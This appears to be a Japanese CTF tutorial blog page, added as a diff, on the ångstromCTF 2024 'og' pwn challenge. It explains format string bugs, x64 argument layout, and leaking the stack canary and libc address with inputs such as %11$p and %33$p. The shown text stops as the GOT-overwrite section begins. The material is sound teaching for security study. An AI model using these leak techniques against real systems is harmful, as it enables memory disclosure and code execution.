@@ -1,0 +1,550 @@
+<!DOCTYPE html><html lang="ja"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1"><title>よちよち CTFer の Pwn 超入門 1 - FSB の基礎と ROP のテクニック 編- | かえるのひみつきち</title><meta name="description" content="よちよち CTFer の Pwn 超入門 1 - FSB の基礎と ROP のテクニック 編-"><link rel="canonical" href="https://kashiwaba-yuki.com/ctf-pwn-og/"><meta name="giscus:backlink" content="https://kashiwaba-yuki.com/ctf-pwn-og/"><link rel="icon" type="image/png" href="/icon.png"><link rel="apple-touch-icon" href="/icon.png"><link rel="alternate" type="application/rss+xml" title="かえるのひみつきち" href="/rss.xml"><meta property="og:title" content="よちよち CTFer の Pwn 超入門 1 - FSB の基礎と ROP のテクニック 編- | かえるのひみつきち"><meta property="og:description" content="よちよち CTFer の Pwn 超入門 1 - FSB の基礎と ROP のテクニック 編-"><meta property="og:site_name" content="かえるのひみつきち"><meta property="og:url" content="https://kashiwaba-yuki.com/ctf-pwn-og/"><meta property="og:image" content="https://kashiwaba-yuki.com/media/cards/ctf-pwn-og.png"><meta property="og:type" content="article"><script>
+      try {
+        if (localStorage.getItem('theme') === 'dark') document.documentElement.dataset.theme = 'dark';
+      } catch {}
+    </script><link rel="stylesheet" href="/_astro/_..DrhQLvix.css"><link rel="stylesheet" href="/_astro/Layout.GfBs9s8v.css"></head><body><a class="skip" href="#main">本文へ</a><header class="site-header" id="top"><div class="wrap topbar"><a href="/" class="brand" aria-label="かえるのひみつきち"><img class="site-icon" src="/icon.png" width="50" height="50" alt=""></a><nav id="navigation" aria-label="メイン"><a lang="en" href="/">Home</a><a lang="en" href="/tags/">Tags</a><a lang="en" href="/archive/">Archive</a><a lang="en" href="/about/">Profile</a></nav><div class="tools"><button class="search-opener" aria-label="記事を検索" aria-haspopup="dialog"><svg xmlns="http://www.w3.org/2000/svg" width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-search" aria-hidden="true"><path d="m21 21-4.34-4.34"></path><circle cx="11" cy="11" r="8"></circle></svg><span>記事を検索</span><kbd>/</kbd></button><a class="language" href="/tag/english/"><svg xmlns="http://www.w3.org/2000/svg" width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-globe" aria-hidden="true"><circle cx="12" cy="12" r="10"></circle><path d="M12 2a14.5 14.5 0 0 0 0 20 14.5 14.5 0 0 0 0-20"></path><path d="M2 12h20"></path></svg>English</a><button class="icon-button theme" aria-label="ダークモード"><svg xmlns="http://www.w3.org/2000/svg" width="21" height="21" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-moon moon" aria-hidden="true"><path d="M20.985 12.486a9 9 0 1 1-9.473-9.472c.405-.022.617.46.402.803a6 6 0 0 0 8.268 8.268c.344-.215.825-.004.803.401"></path></svg><svg xmlns="http://www.w3.org/2000/svg" width="21" height="21" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-sun sun" aria-hidden="true"><circle cx="12" cy="12" r="4"></circle><path d="M12 2v2"></path><path d="M12 20v2"></path><path d="m4.93 4.93 1.41 1.41"></path><path d="m17.66 17.66 1.41 1.41"></path><path d="M2 12h2"></path><path d="M20 12h2"></path><path d="m6.34 17.66-1.41 1.41"></path><path d="m19.07 4.93-1.41 1.41"></path></svg></button><button class="icon-button nav-toggle" aria-label="メニュー" aria-expanded="false" aria-controls="navigation"><svg xmlns="http://www.w3.org/2000/svg" width="23" height="23" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-menu" aria-hidden="true"><path d="M4 5h16"></path><path d="M4 12h16"></path><path d="M4 19h16"></path></svg></button></div></div></header><main id="main"><article class="reading"><a class="back" href="/"><svg xmlns="http://www.w3.org/2000/svg" width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-left" aria-hidden="true"><path d="m12 19-7-7 7-7"></path><path d="M19 12H5"></path></svg> 記事一覧へ</a><header><h1>よちよち CTFer の Pwn 超入門 1 - FSB の基礎と ROP のテクニック 編-</h1><time datetime="2024-06-14T00:00:00.000Z"><svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-calendar-days" aria-hidden="true"><path d="M8 2v3"></path><path d="M16 2v3"></path><rect x="3" y="3" width="18" height="18" rx="2"></rect><path d="M3 9h18"></path><path d="M8 13h.01"></path><path d="M12 13h.01"></path><path d="M16 13h.01"></path><path d="M8 17h.01"></path><path d="M12 17h.01"></path><path d="M16 17h.01"></path></svg> 2024.06.14</time><div class="chips"><a href="/tag/rev/">Rev</a><a href="/tag/pwn/">Pwn</a></div></header><details class="toc" open><summary>もくじ</summary><a href="#もくじ">もくじ</a><a href="#問題の概要-ogpwn">問題の概要 og(Pwn)</a><a href="#フォーマット文字列攻撃の基本と実践">フォーマット文字列攻撃の基本と実践</a><a class="nested" href="#fsb-とは">FSB とは</a><a class="nested" href="#fsb-で出力可能な値">FSB で出力可能な値</a><a class="nested" href="#fsb-で-canary-をリークする">FSB で Canary をリークする</a><a class="nested" href="#fsb-で-libc-のベースアドレスをリークする">FSB で libc のベースアドレスをリークする</a><a class="nested" href="#fsb-で-got-オーバーライドを行う">FSB で GOT オーバーライドを行う</a><a class="nested" href="#解法-1onegadget-で-shell-を取得する">解法 1：OneGadget で Shell を取得する</a><a class="nested" href="#おまけfmtstr_payload--のペイロードに任意のフォーマット文字を連結する">おまけ：fmtstr_payload  のペイロードに任意のフォーマット文字を連結する</a><a href="#rop-と-canary-bypass-の実践">ROP と Canary Bypass の実践</a><a class="nested" href="#canary-bypass-を行う">Canary Bypass を行う</a><a class="nested" href="#rop-gadget-を集める">ROP Gadget を集める</a><a class="nested" href="#入力の制約を回避する">入力の制約を回避する</a><a class="nested" href="#解法-2rop-で-shell-を取得する">解法 2：ROP で Shell を取得する</a><a href="#その他の-rop-テクニック">その他の ROP テクニック</a><a class="nested" href="#rbp-の置き換えによる-rop-テクニック">RBP の置き換えによる ROP テクニック</a><a class="nested" href="#shell-code-の埋め込み">Shell Code の埋め込み</a><a href="#まとめ">まとめ</a></details><div class="prose"><p>最近 Pwn の勉強を始めました。</p>
+<p>今回はチームの Pwn 担当のアドバイス受けつつ、ångstromCTF 2024 の og を題材にフォーマット文字列攻撃と ROP のテクニックを学んだので Pwn の入門テクニックとしてまとめていきます。</p>
+<!-- omit in toc -->
+<h2 id="もくじ">もくじ</h2>
+<ul>
+<li><a href="#%E5%95%8F%E9%A1%8C%E3%81%AE%E6%A6%82%E8%A6%81-ogpwn">問題の概要 og(Pwn)</a></li>
+<li><a href="#%E3%83%95%E3%82%A9%E3%83%BC%E3%83%9E%E3%83%83%E3%83%88%E6%96%87%E5%AD%97%E5%88%97%E6%94%BB%E6%92%83%E3%81%AE%E5%9F%BA%E6%9C%AC%E3%81%A8%E5%AE%9F%E8%B7%B5">フォーマット文字列攻撃の基本と実践</a>
+<ul>
+<li><a href="#fsb-%E3%81%A8%E3%81%AF">FSB とは</a></li>
+<li><a href="#fsb-%E3%81%A7%E5%87%BA%E5%8A%9B%E5%8F%AF%E8%83%BD%E3%81%AA%E5%80%A4">FSB で出力可能な値</a></li>
+<li><a href="#fsb-%E3%81%A7-canary-%E3%82%92%E3%83%AA%E3%83%BC%E3%82%AF%E3%81%99%E3%82%8B">FSB で Canary をリークする</a></li>
+<li><a href="#fsb-%E3%81%A7-libc-%E3%81%AE%E3%83%99%E3%83%BC%E3%82%B9%E3%82%A2%E3%83%89%E3%83%AC%E3%82%B9%E3%82%92%E3%83%AA%E3%83%BC%E3%82%AF%E3%81%99%E3%82%8B">FSB で libc のベースアドレスをリークする</a></li>
+<li><a href="#fsb-%E3%81%A7-got-%E3%82%AA%E3%83%BC%E3%83%90%E3%83%BC%E3%83%A9%E3%82%A4%E3%83%89%E3%82%92%E8%A1%8C%E3%81%86">FSB で GOT オーバーライドを行う</a></li>
+<li><a href="#%E8%A7%A3%E6%B3%95-1onegadget-%E3%81%A7-shell-%E3%82%92%E5%8F%96%E5%BE%97%E3%81%99%E3%82%8B">解法 1：OneGadget で Shell を取得する</a></li>
+<li><a href="#%E3%81%8A%E3%81%BE%E3%81%91fmtstr_payload--%E3%81%AE%E3%83%9A%E3%82%A4%E3%83%AD%E3%83%BC%E3%83%89%E3%81%AB%E4%BB%BB%E6%84%8F%E3%81%AE%E3%83%95%E3%82%A9%E3%83%BC%E3%83%9E%E3%83%83%E3%83%88%E6%96%87%E5%AD%97%E3%82%92%E9%80%A3%E7%B5%90%E3%81%99%E3%82%8B">おまけ：fmtstr_payload  のペイロードに任意のフォーマット文字を連結する</a></li>
+</ul>
+</li>
+<li><a href="#rop-%E3%81%A8-canary-bypass-%E3%81%AE%E5%AE%9F%E8%B7%B5">ROP と Canary Bypass の実践</a>
+<ul>
+<li><a href="#canary-bypass-%E3%82%92%E8%A1%8C%E3%81%86">Canary Bypass を行う</a></li>
+<li><a href="#rop-gadget-%E3%82%92%E9%9B%86%E3%82%81%E3%82%8B">ROP Gadget を集める</a></li>
+<li><a href="#%E5%85%A5%E5%8A%9B%E3%81%AE%E5%88%B6%E7%B4%84%E3%82%92%E5%9B%9E%E9%81%BF%E3%81%99%E3%82%8B">入力の制約を回避する</a></li>
+<li><a href="#%E8%A7%A3%E6%B3%95-2rop-%E3%81%A7-shell-%E3%82%92%E5%8F%96%E5%BE%97%E3%81%99%E3%82%8B">解法 2：ROP で Shell を取得する</a></li>
+</ul>
+</li>
+<li><a href="#%E3%81%9D%E3%81%AE%E4%BB%96%E3%81%AE-rop-%E3%83%86%E3%82%AF%E3%83%8B%E3%83%83%E3%82%AF">その他の ROP テクニック</a>
+<ul>
+<li><a href="#rbp-%E3%81%AE%E7%BD%AE%E3%81%8D%E6%8F%9B%E3%81%88%E3%81%AB%E3%82%88%E3%82%8B-rop-%E3%83%86%E3%82%AF%E3%83%8B%E3%83%83%E3%82%AF">RBP の置き換えによる ROP テクニック</a></li>
+<li><a href="#shell-code-%E3%81%AE%E5%9F%8B%E3%82%81%E8%BE%BC%E3%81%BF">Shell Code の埋め込み</a></li>
+</ul>
+</li>
+<li><a href="#%E3%81%BE%E3%81%A8%E3%82%81">まとめ</a></li>
+</ul>
+<h2 id="問題の概要-ogpwn">問題の概要 og(Pwn)</h2>
+<blockquote>
+<p>only the ogs remember go</p>
+</blockquote>
+<p>この問題で提供される問題バイナリ(ELF)は、主に main と go という 2 つの関数で構成されています。</p>
+<p>以下は、各関数のデコンパイル結果です。</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c"><span style="color:var(--astro-code-token-keyword)">int64_t</span> <span style="color:var(--astro-code-token-function)">go</span>()
+{
+    <span style="color:var(--astro-code-token-keyword)">void*</span> fsbase;
+    <span style="color:var(--astro-code-token-keyword)">int64_t</span> rax <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-keyword)">*</span>(<span style="color:var(--astro-code-token-keyword)">uint64_t*</span>)((<span style="color:var(--astro-code-token-keyword)">char*</span>)fsbase <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">28</span>);
+    <span style="color:var(--astro-code-token-function)">setbuf(stdin</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> nullptr)</span>;
+    <span style="color:var(--astro-code-token-function)">setbuf(stdout</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> nullptr)</span>;
+    <span style="color:var(--astro-code-token-function)">setbuf(stderr</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> nullptr)</span>;
+    <span style="color:var(--astro-code-token-function)">printf(</span><span style="color:var(--astro-code-token-string-expression)">"kill $PPID; Enter your name: "</span><span style="color:var(--astro-code-token-function)">)</span>;
+    <span style="color:var(--astro-code-token-keyword)">void</span> var_38;
+    <span style="color:var(--astro-code-token-function)">fgets(</span><span style="color:var(--astro-code-token-keyword)">&amp;</span><span style="color:var(--astro-code-token-function)">var_38</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> </span><span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">42</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> stdin)</span>;
+    <span style="color:var(--astro-code-token-function)">printf(</span><span style="color:var(--astro-code-token-string-expression)">"Gotta go. See you around, "</span><span style="color:var(--astro-code-token-function)">)</span>;
+    <span style="color:var(--astro-code-token-function)">printf(</span><span style="color:var(--astro-code-token-keyword)">&amp;</span><span style="color:var(--astro-code-token-function)">var_38)</span>;
+    <span style="color:var(--astro-code-token-keyword)">if</span> (rax <span style="color:var(--astro-code-token-keyword)">==</span> <span style="color:var(--astro-code-token-keyword)">*</span>(<span style="color:var(--astro-code-token-keyword)">uint64_t*</span>)((<span style="color:var(--astro-code-token-keyword)">char*</span>)fsbase <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">28</span>))
+    {
+        <span style="color:var(--astro-code-token-keyword)">return</span> (rax <span style="color:var(--astro-code-token-keyword)">-</span> <span style="color:var(--astro-code-token-keyword)">*</span>(<span style="color:var(--astro-code-token-keyword)">uint64_t*</span>)((<span style="color:var(--astro-code-token-keyword)">char*</span>)fsbase <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">28</span>));
+    }
+    <span style="color:var(--astro-code-token-function)">__stack_chk_fail()</span>;
+<span style="color:var(--astro-code-token-comment)">    /* no return */</span>
+}
+
+
+<span style="color:var(--astro-code-token-keyword)">int32_t</span> <span style="color:var(--astro-code-token-function)">main</span>(<span style="color:var(--astro-code-token-keyword)">int32_t</span> argc<span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-keyword)">char**</span> argv<span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-keyword)">char**</span> envp)
+{
+    <span style="color:var(--astro-code-token-function)">go()</span>;
+    <span style="color:var(--astro-code-token-keyword)">return</span> <span style="color:var(--astro-code-token-constant)">0</span>;
+}
+</code></pre>
+<p>バイナリを見てもわかりますが、このプログラムでは Canary が有効化されています。</p>
+<p>また、PIE が無効で RELRO(Relocation Read-Only) は Partial RELRO なので、比較的容易に GOT オーバーライドを使用できそうなことがわかります。</p>
+<p><img src="/media/2024-06-04-ctf-pwn-og/image-20240604211454156.png" alt="image-20240604211454156"></p>
+<p>プログラムのデコンパイル結果を読むと、<code>fgets(&amp;var_38, 0x42, stdin);</code> で最大 0x42 バイト分の入力を受け取って RBP-0x30 に格納しています。</p>
+<p>つまり、ここにはバッファオーバーフローの脆弱性があります。</p>
+<p>また、<code>printf(&amp;var_38);</code>では受け取った入力を printf で出力しており、フォーマット文字列攻撃も可能であることがわかります。</p>
+<p>ここまでの確認結果から、この問題ではフォーマット文字列攻撃を利用して Canary をリークして BoF 攻撃を成功させたり、GOT オーバーライドによって任意のアドレスのコードを実行したりすることで Flag を取得できると予想できます。</p>
+<h2 id="フォーマット文字列攻撃の基本と実践">フォーマット文字列攻撃の基本と実践</h2>
+<p>フォーマット文字列攻撃を実践するために、まずは以下の神記事の内容を中心に FSB(Format String Bug) の悪用の典型を押さえておくことにします。</p>
+<p>参考：<a href="https://ptr-yudai.hatenablog.com/entry/2018/10/06/234120">Format String Exploitを試してみる - CTFするぞ</a></p>
+<p>参考：<a href="https://book.hacktricks.xyz/v/jp/binary-exploitation/format-strings">Format Strings | Japanese - Ht | HackTricks</a></p>
+<h3 id="fsb-とは">FSB とは</h3>
+<p>FSB は、printf や sprintf、fprintf などの関数の最初の引数にフォーマッタを含む攻撃者のテキストを入力可能なプログラムの脆弱性を指します。</p>
+<p>今回の問題バイナリでは、ユーザが入力したデータが <code>printf(&amp;var_38);</code> にて printf 関数の引数として与えられているため、FSB の脆弱性が存在すると判断できます。</p>
+<p>printf などの関数では、以下のようなフォーマッタを使用できます。</p>
+<p>フォーマッタは % 記号、フラグ、変換文字列の長さを指定する 10 進数文字列、変換指定子などで構成されます。</p>
+<p>以下は、一般的な変換指定子とその用途です。</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c"><span style="color:var(--astro-code-token-keyword)">%</span>d —<span style="color:var(--astro-code-token-keyword)">&gt;</span> <span style="color:var(--astro-code-token-keyword)">int</span>(Decimal)
+<span style="color:var(--astro-code-token-keyword)">%</span>u —<span style="color:var(--astro-code-token-keyword)">&gt;</span> Unsigned <span style="color:var(--astro-code-token-keyword)">int</span>(Decimal)
+<span style="color:var(--astro-code-token-keyword)">%</span>x —<span style="color:var(--astro-code-token-keyword)">&gt;</span> Unsigned <span style="color:var(--astro-code-token-keyword)">int</span>(Hex)
+<span style="color:var(--astro-code-token-keyword)">%</span>08x —<span style="color:var(--astro-code-token-keyword)">&gt;</span> <span style="color:var(--astro-code-token-constant)">8</span> hex bytes
+<span style="color:var(--astro-code-token-keyword)">%</span>f <span style="color:var(--astro-code-token-keyword)">-&gt;</span> <span style="color:var(--astro-code-token-keyword)">double</span>(Decimal)
+<span style="color:var(--astro-code-token-keyword)">%</span>c <span style="color:var(--astro-code-token-keyword)">-&gt;</span> Unsigned <span style="color:var(--astro-code-token-keyword)">char</span>
+<span style="color:var(--astro-code-token-keyword)">%</span>s —<span style="color:var(--astro-code-token-keyword)">&gt;</span> String
+<span style="color:var(--astro-code-token-keyword)">%</span>p —<span style="color:var(--astro-code-token-keyword)">&gt;</span> Pointer
+<span style="color:var(--astro-code-token-keyword)">%</span>n —<span style="color:var(--astro-code-token-keyword)">&gt;</span> Number of written bytes to pointer
+<span style="color:var(--astro-code-token-keyword)">%</span>hn —<span style="color:var(--astro-code-token-keyword)">&gt;</span> Occupies <span style="color:var(--astro-code-token-constant)">2</span> bytes instead of <span style="color:var(--astro-code-token-constant)">4</span>
+<span style="color:var(--astro-code-token-keyword)">&lt;</span>n<span style="color:var(--astro-code-token-keyword)">&gt;</span>$X —<span style="color:var(--astro-code-token-keyword)">&gt;</span> Direct access<span style="color:var(--astro-code-token-punctuation)">,</span> Example: (<span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-constant)">%3$d</span><span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-punctuation)">,</span> var1<span style="color:var(--astro-code-token-punctuation)">,</span> var2<span style="color:var(--astro-code-token-punctuation)">,</span> var3) —<span style="color:var(--astro-code-token-keyword)">&gt;</span> Access to var3
+</code></pre>
+<p>参考：<a href="https://www.k-cube.co.jp/wakaba/server/func/fprintf.html">fprintf()</a></p>
+<p>特に f、c、s、p 以外の整数を扱う変換指定子の場合、以下の長さ修飾子を <code>%hhn</code> のように使用することで引数に渡した値を指定した長さの通りに扱うことができます。</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-function)">hh</span> -<span style="color:var(--astro-code-token-keyword)">&gt;</span> <span style="color:var(--astro-code-token-constant)">1</span> <span style="color:var(--astro-code-token-string)">byte</span>(<span style="color:var(--astro-code-token-function)">harf-half</span>)
+<span style="color:var(--astro-code-token-function)">h</span> -<span style="color:var(--astro-code-token-keyword)">&gt;</span> <span style="color:var(--astro-code-token-constant)">2</span> <span style="color:var(--astro-code-token-string)">byte</span>(<span style="color:var(--astro-code-token-function)">harf</span>)
+<span style="color:var(--astro-code-token-function)">l</span> -<span style="color:var(--astro-code-token-keyword)">&gt;</span> <span style="color:var(--astro-code-token-constant)">8</span> <span style="color:var(--astro-code-token-string)">byte</span>(<span style="color:var(--astro-code-token-function)">long</span>)
+</code></pre>
+<p>このようなフォーマッタを使用し、<code>printf(&amp;var_38);</code> のように printf の第 1 引数をユーザがコントロールできる場合には FSB を悪用してスタックやメモリ内のデータをリークしたり、任意のデータを改ざんすることが可能になります。</p>
+<p>このような悪用が可能な理由は、printf や sprintf、fprintf などの関数は可変長引数を取るため、関数側では実際にいくつの引数を与えられているか判断できないためです。</p>
+<p>そのため、関数は第 1 引数のフォーマット文字列の数だけレジスタやスタックの値を表示しようとします。(%n を使用する場合は出力した文字数を引数のポインタに書き込みます)</p>
+<p>FSB を利用した具体的な悪用方法は後述します。</p>
+<h3 id="fsb-で出力可能な値">FSB で出力可能な値</h3>
+<p>CTF で FSB を悪用する場合、埋め込んだフォーマッタが実際にどのレジスタやスタックの値を参照するのかを事前に把握しておく必要があります。</p>
+<p>Linux の x64 呼び出し規約の場合、各引数は通常、以下に格納されます。</p>
+<table>
+<thead>
+<tr>
+<th style="text-align: center">引数</th>
+<th style="text-align: center">格納先</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: center">第 1 引数</td>
+<td style="text-align: center">RDI</td>
+</tr>
+<tr>
+<td style="text-align: center">第 2 引数</td>
+<td style="text-align: center">RSI</td>
+</tr>
+<tr>
+<td style="text-align: center">第 3 引数</td>
+<td style="text-align: center">RDX</td>
+</tr>
+<tr>
+<td style="text-align: center">第 4 引数</td>
+<td style="text-align: center">RCX</td>
+</tr>
+<tr>
+<td style="text-align: center">第 5 引数</td>
+<td style="text-align: center">R8</td>
+</tr>
+<tr>
+<td style="text-align: center">第 6 引数</td>
+<td style="text-align: center">R9</td>
+</tr>
+<tr>
+<td style="text-align: center">第 7 引数以降</td>
+<td style="text-align: center">スタックアドレス</td>
+</tr>
+</tbody>
+</table>
+<p>第 1 引数にはフォーマッタが格納されるため、フォーマットストリング攻撃では基本的に第 2 引数以降のレジスタの値を順に参照していき、6 つ目のフォーマッタからスタックの情報を参照するようになります。(この時のスタックトップには多くの場合第 1 引数に格納されるフォーマッタを含むテキストが入ります)</p>
+<p>実際にこの挙動を gdb で確認してみます。</p>
+<p>今回の問題バイナリ og で FSB を悪用できるのは以下の箇所です。</p>
+<p>スタック領域の RBP-0x30 には事前にユーザ入力から与えられたフォーマッタを含む文字列が格納されています。</p>
+<p><img src="/media/2024-06-04-ctf-pwn-og/image-20240606214521784.png" alt="image-20240606214521784"></p>
+<p>実際に 0x401239 にブレークポイントを設定して <code>AAAABBBB_%p_%p_%p_%p_%p_%p_%p_%p_%p_%p</code> という文字列を入力した場合のデバッグを行います。</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-function)">b</span> <span style="color:var(--astro-code-token-string)">*0x401239</span>
+<span style="color:var(--astro-code-token-function)">r</span>
+<span style="color:var(--astro-code-token-comment)"># AAAABBBB_%p_%p_%p_%p_%p_%p_%p_%p_%p_%p を入力</span>
+</code></pre>
+<p>この時 printf で出力されたのは <code>AAAABBBB_0x7fffffffba20_(nil)_0x7ffff7e9a887_0x1a_(nil)_0x4242424241414141_0x255f70255f70255f_0x5f70255f70255f70_0x70255f70255f7025_0xa70255f70255f</code> というテキストでした。</p>
+<p>AAAABBBB は入力値がそのまま出力されていますが、<code>0x7fffffffba20_(nil)_0x7ffff7e9a887_0x1a_(nil)</code> までの範囲には第 2 引数の RSI レジスタから R9 レジスタまでの値が順に格納されています。(<code>%p</code> による出力のため、0 の値は (nil) として表示されます)</p>
+<p><img src="/media/2024-06-04-ctf-pwn-og/image-20240606220230900.png" alt="image-20240606220230900"></p>
+<p>そして、それ以降の <code>0x4242424241414141_0x255f70255f70255f_0x5f70255f70255f70_0x70255f70255f7025_0xa70255f70255f</code> からスタックの値が順に出力されていることがわかります。</p>
+<p>gdb でこのタイミングの RBP-0x30 以降のスタック領域を参照すると、printf でリークした値と一致することがわかります。</p>
+<p><img src="/media/2024-06-04-ctf-pwn-og/image-20240606220444467.png" alt="image-20240606220444467"></p>
+<p>また、多くの場合 $ 記号による変換指定を使用する場合、特定の位置の引数を明示的に指定することも可能です。</p>
+<p>例えば、<code>AAAABBBB_%6$p</code> という入力を与えた場合、<code>%6$p</code> によって 6 番目の出力(printf の引数が格納されるスタックアドレス)の値のみを print することも可能です。</p>
+<p><img src="/media/2024-06-04-ctf-pwn-og/image-20240606221024478.png" alt="image-20240606221024478"></p>
+<p>この方法を応用することで、printf の引数が格納されるスタックアドレスから大きく離れたアドレスの値をリークすることもできるようになります。</p>
+<h3 id="fsb-で-canary-をリークする">FSB で Canary をリークする</h3>
+<p>続いて、FSB で任意の Canary の値をリークしていきます。</p>
+<p>Canary は通常各関数のプロローグでスタックに保存されるので、FSB で容易にリークすることが可能です。</p>
+<p>今回の問題バイナリの場合、Canary は go 関数内で RBP-0x8 のアドレスに格納されています。</p>
+<p>FSB の悪用に使用するフォーマッタが格納されている RBP-0x30 のアドレスには <code>%6$p</code> でアクセスできるので、Canary が格納されるスタック領域には <code>(0x30-0x8)//0x8 = 5</code> を加算した <code>%11$p</code> でアクセスできます。</p>
+<p>実際にこの入力を与えることで go 関数内のスタックから Canary をリークできます。(Canary の値はプログラムを実行する度にランダムに設定されます)</p>
+<p><img src="/media/2024-06-04-ctf-pwn-og/image-20240606222639190.png" alt="image-20240606222639190"></p>
+<p>しかし、状況によっては BoF によってスタックを破壊してしまっている場合など、go 関数内の RBP-0x8 のアドレスから Canary を取得できない場合があります。</p>
+<p>以下は Canary を破壊してしまっているために <code>%11$p</code> の出力結果が 0x4141414141414141 となってしまっている例です。</p>
+<p><img src="/media/2024-06-04-ctf-pwn-og/image-20240606222828946.png" alt="image-20240606222828946"></p>
+<p>このような場合には、FSB の悪用が可能な関数内の printf が参照しているスタックアドレスより深いアドレスのスタックに保存される Canary をターゲットにするとリークが可能になります。</p>
+<p>今回の場合はまず、go 関数内にブレークポイントを設定して、TSL(<code>fs:0x28</code>) から取得してきた Canary の値(0xba2d86a755c0c400) を確認し、<code>searchmem 0xba2d86a755c0c400</code> にて他のスタック領域に Canary が埋め込まれていないかを調べます。</p>
+<p>すると、以下のように go 関数の RSP が指すアドレスより深いアドレスにある 0x7fffffffdc18 にも Canary  と同じ値が埋め込まれていることがわかりました。</p>
+<p><img src="/media/2024-06-04-ctf-pwn-og/image-20240606230423319.png" alt="image-20240606230423319"></p>
+<p>このアドレスには、main 関数の実行前に呼び出される <code>__libc_start_call_main</code> の中で TLS から取得した Canary の値をスタックに保存した際の情報が残存しているようです。</p>
+<p><img src="/media/2024-06-04-ctf-pwn-og/image-20240606230322555.png" alt="image-20240606230322555"></p>
+<p>このアドレスと go 関数の RBP-0x30 との差分は 0xd8 で、0xd8//0x8 = 27 から、<code>%33$p</code> でも Canary をリークできそうです。</p>
+<p>実際に、<code>%11$p</code> と <code>%33$p</code> で同じ値をリークできる上に、go 関数のスタックが BoF で破壊されている場合でも Canary のリークに成功することを確認できます。</p>
+<p><img src="/media/2024-06-04-ctf-pwn-og/image-20240606231708048.png" alt="image-20240606231708048"></p>
+<p>この方法でリークした Canary は後程 BoF の脆弱性を悪用する場合に使用します。</p>
+<h3 id="fsb-で-libc-のベースアドレスをリークする">FSB で libc のベースアドレスをリークする</h3>
+<p>次は、後程 ROP や OneGadget を使用するために、FSB でライブラリ関数のアドレスをリークして libc のバージョンを特定します。</p>
+<p>FSB でライブラリ関数のアドレスをリークするテクニックの 1 つとして、main 関数のスタックに保持されている <code>__libc_start_main_ret </code> のリターンアドレスをリークさせる手法があります。</p>
+<p>今回のバイナリの場合、go 関数のリターンアドレスが格納されているアドレスに 16 バイト加算した位置に <code>__libc_start_main_ret </code> のリターンアドレスが記録されています。</p>
+<p>つまり、<code>(0x30+0x8+0x10)//8 = 9</code> を加算した <code>%15$p</code> をリークすると <code>__libc_start_main_ret </code> のアドレスを特定できます。</p>
+<p><img src="/media/2024-06-04-ctf-pwn-og/image-20240606234914053.png" alt="image-20240606234914053"></p>
+<p>ここで、問題サーバに接続して FSB でこのアドレスをリークすると、 <code>__libc_start_main_ret </code> の末尾が 0xd90 であることを特定できます。</p>
+<p><img src="/media/2024-06-04-ctf-pwn-og/image-20240606235228460.png" alt="image-20240606235228460"></p>
+<p>そのため、ここから問題サーバの libc のバージョンもある程度絞り込むことができます。</p>
+<p><img src="/media/2024-06-04-ctf-pwn-og/image-20240606235215536.png" alt="image-20240606235215536"></p>
+<p>ちなみに今回は問題サーバの Dockerfile も与えられているため、ここからも libc のバージョンが <code>2.35-0ubuntu3.6</code> であることを特定することができます。</p>
+<p><img src="/media/2024-06-04-ctf-pwn-og/image-20240606235817115.png" alt="image-20240606235817115"></p>
+<h3 id="fsb-で-got-オーバーライドを行う">FSB で GOT オーバーライドを行う</h3>
+<p>FSB で Canary や libc 関数のアドレスをリークできることがわかりましたが、現在の go 関数の実装では、入力を 1 度受け取って printf で出力したらそのままプログラムが終了してしまいます。</p>
+<p>問題サーバで実行されているバイナリは fork 型ではなく、Canary やライブラリ関数のロードアドレスは毎回ランダムに決定されるため、このままではせっかくメモリ内のデータをリークしてもエクスプロイトにつなげることができません。</p>
+<p>このような問題を回避するためには、BoF や GOT オーバーライドなどの攻撃手法を利用して、入力を受け付ける悪用可能な関数を繰り返し実行させる必要があります。</p>
+<p>すでに確認している通り、今回の問題バイナリは PIE が無効で RELRO(Relocation Read-Only) は Partial RELRO なので GOT オーバーライドを使用できそうです。</p>
